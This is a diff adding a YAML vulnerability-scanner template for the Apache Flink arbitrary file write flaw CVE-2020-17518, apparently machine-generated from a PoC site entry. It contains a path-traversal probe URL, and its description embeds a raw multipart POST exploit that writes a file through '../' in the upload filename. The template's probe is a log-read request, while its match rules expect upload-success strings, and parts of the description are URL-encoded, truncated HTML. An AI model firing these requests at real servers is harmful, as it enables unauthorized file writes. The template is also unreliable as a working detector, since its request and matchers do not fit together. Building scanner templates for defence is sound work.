@@ -1,0 +1,125 @@
+Id:
+VulnIde: 'vuln-Tss-20137'
+Name: 'Apache Flink任意文件写入漏洞(CVE-2020-17518)'
+CVEId: 'CVE-2020-17518'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/jobmanager/logs/..%252f..%252f..%252f..%252f..%252f..%252f..%252f..%252f..%252f..%252f..%252f..%252fetc%252fsuccess'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      upload success
+      上传成功
+      save path
+      文件上传成功
+      shell.jpg
+      /scripts/
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-434'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Apache Flink任意文件写入漏洞(CVE-2020-17518)
+  
+  【复现要点（语料节选）】
+  %3Ch1%3E## 简介%3C/h1%3E
+  %3Cp%3EApache Flink是一个开源流处理框架，具有强大的流处理和批处理功能%3C/p%3E
+  %3Ch3%3E影响版本%3C/h3%3E
+  %3Cp%3E1.11.0%3C/p%3E
+  %3Cp%3E1.11.1%3C/p%3E
+  %3Cp%3E1.11.2%3C/p%3E
+  %3Ch3%3E漏洞利用%3C/h3%3E
+  %3Cp%3E%3Cimg src="https://file.xsssql.com/ueditor/php/upload/image/20250526/1748270684584444.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E写入EXP：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /jars/upload HTTP/1.1
+  Host: 127.0.0.1:8081
+  Accept-Encoding: gzip, deflate
+  Accept: */*
+  Accept-Language: en
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/87.0.4280.88 Safari/537.36
+  Connection: close
+  Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryoZ8meKnrrso89R6Y
+  Content-Length: 185
+  ------WebKitFormBoundaryoZ8meKnrrso89R6Y
+  Content-Disposition: form-data; name="jarfile"; filename="../../../../../../tmp/success"
+  zzzzzzz
+  ------WebKitFormBoundaryoZ8meKnrrso89R6Y--
+  %3C/pre%3E
+  %3Cp%3E%3Cimg src="https://file.xsssql.com/ueditor/php/upload/image/20250526/1748270684131545.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E验证写入:%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Ehttp://127.0.0.1/jobmanager/logs/..%252f..%252f..%252f..%252f..%252f..%252f..%252f..%252f..%
+  
+  【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+  【语料来源】xsssql（xsssql/aid-64686）
+Solution: |-
+  上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=164686
+  https://github.com/BaizeSec/bylibrary/tree/main/docs
+  https://file.xsssql.com/ueditor/php/upload/image/20250526/1748270684584444.png
+  https://file.xsssql.com/ueditor/php/upload/image/20250526/1748270684131545.png
+  https://file.xsssql.com/ueditor/php/upload/image/20250526/1748270684914351.png
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Apache Flink任意文件写入漏洞(CVE-2020-17518)
+    Description: |
+      【语料描述】Apache Flink任意文件写入漏洞(CVE-2020-17518)
+      
+      【复现要点（语料节选）】
+      %3Ch1%3E## 简介%3C/h1%3E
+      %3Cp%3EApache Flink是一个开源流处理框架，具有强大的流处理和批处理功能%3C/p%3E
+      %3Ch3%3E影响版本%3C/h3%3E
+      %3Cp%3E1.11.0%3C/p%3E
+      %3Cp%3E1.11.1%3C/p%3E
+      %3Cp%3E1.11.2%3C/p%3E
+      %3Ch3%3E漏洞利用%3C/h3%3E
+      %3Cp%3E%3Cimg src="https://file.xsssql.com/ueditor/php/upload/image/20250526/1748270684584444.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E写入EXP：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /jars/upload HTTP/1.1
+      Host: 127.0.0.1:8081
+      Accept-Encoding: gzip, deflate
+      Accept: */*
+      Accept-Language: en
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/87.0.4280.88 Safari/537.36
+      Connection: close
+      Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryoZ8meKnrrso89R6Y
+      Content-Length: 185
+      ------WebKitFormBoundaryoZ8meKnrrso89R6Y
+      Content-Disposition: form-data; name="jarfile"; filename="../../../../../../tmp/success"
+      zzzzzzz
+      ------WebKitFormBoundaryoZ8meKnrrso89R6Y--
+      %3C/pre%3E
+      %3Cp%3E%3Cimg src="https://file.xsssql.com/ueditor/php/upload/image/20250526/1748270684131545.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E验证写入:%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Ehttp://127.0.0.1/jobmanager/logs/..%252f..%252f..%252f..%252f..%252f..%252f..%252f..%252f..%
+      
+      【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+      【语料来源】xsssql（xsssql/aid-64686）
+    Solution: |
+      上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Upload (xsssql aid-64686)
+    Description: |
+      [Corpus] Arbitrary File Upload in the component described by the article (aid-64686). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Rename and isolate uploaded files, validate type/content against an allowlist, and disable execution on upload directories.
+    AffectedProducts: ""
